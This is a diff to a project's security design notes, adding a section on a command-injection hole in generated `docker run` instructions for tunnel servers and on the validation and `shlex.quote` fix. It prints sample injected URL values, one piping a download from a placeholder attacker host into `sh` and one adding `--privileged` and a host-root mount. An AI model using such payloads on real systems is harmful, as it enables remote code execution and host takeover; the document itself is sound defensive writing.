@@ -1384,9 +1384,57 @@ connected — and the importer's `connect_mode` defaults to `tunnel` when the en
 default meant such an entry skipped the guard on a row that is really `direct`, and stored the metadata
 address, a private address while `allow_private_engine_urls` is off (#277), or a URL carrying
 credentials (#275), which discovery and the proxy then dialled. The row's mode decides, because an import
-never changes it; a `tunnel` row's URL is still not validated, since the router dials nothing there
-(#283). Both doors are covered — `POST /config` and the #336 route an ordinary account holds for its own
-rows.
+never changes it; a `tunnel` row's URL is not put through the address guard below, since the router dials
+nothing there (#283) — the shape rule in the next subsection is what applies instead. Both doors are
+covered — `POST /config` and the #336 route an ordinary account holds for its own rows.
+
+### A tunnel server's engine URL is checked for shape, because it is printed as a command (#951)
+
+The address guard above answers "may **this process** connect there", and a tunnel server's `engine_url`
+is dialled by the agent on the inference host, so that question has no answer for it and validation ran
+only on `direct` rows. The value is still not inert: `command.py` writes it into the
+`docker run … -e ENGINE_URL=…` command the create response returns, the Servers card prints, and
+`GET /servers/{id}/connect-instructions` re-prints. Before #951 those values were wrapped in double
+quotes and escaped nothing, so a tunnel row created with
+
+```text
+http://127.0.0.1:8000" ; curl https://attacker.example/x | sh #
+```
+
+came back as a command that ran `curl … | sh` as the operator who pasted it, and
+`x" --privileged -v /:/host "` asked Docker for the host filesystem. Server create is open to any active
+account, and the create route is owner-**or**-admin, so a foreign row's payload reached an admin's
+clipboard too.
+
+Two layers hold now. `proxy/ssrf.validate_tunnel_engine_url` refuses at the write anything that is not an
+http(s) URL with a host, carries credentials (#275), contains a character a shell acts on — whitespace,
+quotes, backtick, `$`, backslash, `;`, `|`, `&`, redirection, parentheses, control bytes — or cannot be
+parsed by httpx (#260). It makes **no DNS lookup**: the answer belongs to the inference host, and sending
+a caller-supplied name through this machine's resolver for a URL this machine never connects to is a
+primitive worth not having. Loopback and LAN hosts remain the normal values, which is what the tunnel
+mode exists for.
+
+`generate_docker_command` then runs every interpolated value through `shlex.quote`, so a row written
+before the guard existed is reprinted as one argument rather than as a second command —
+`connect-instructions` deliberately does not refuse those rows (#62), and refusing them would strand a
+working deployment. The image and the container-name prefix are the same line of the same command, so
+`tunnel_image` is validated at the write as an image reference and `tunnel_container_name` as a
+Docker-legal name (#780's rule for `public_url`, applied to two settings that had only "non-empty"); the
+generated name is coerced as well.
+
+All four doors check it: REST create and PATCH, the register and edit forms, and both config-import
+doors on create and on update. A refusal is `422` on the REST API, an error flash on the page, a skipped
+entry with a warning on import. `tests/test_docker_command_injection.py` reads the generated command the
+way a shell would — `shlex.split`, then look for a second command — and pins that an ordinary URL is
+still printed unquoted.
+
+The authority in `ROUTER_URL` is also checked (`command._CLEAN_NETLOC`), which closes the case where a
+request arrives with an authority nothing validated: Starlette parses the `Host` header with its own
+`_HOST_RE` and falls back to the ASGI scope's server when the header does not match, so shell
+metacharacters were already refused upstream (measured over a raw socket), but an authority that reaches
+`tunnel_ws_url` with nothing behind it produced `ws:///tunnel` — an agent told to dial nothing. A
+well-formed `Host` still selects the dial-back address whenever `public_url` is blank, which is #10.3's
+rule rather than an oversight, and is logged as its own question.
 
 ### What the `true` default assumes: who may register (#451, ruled 2026-12-13)
 
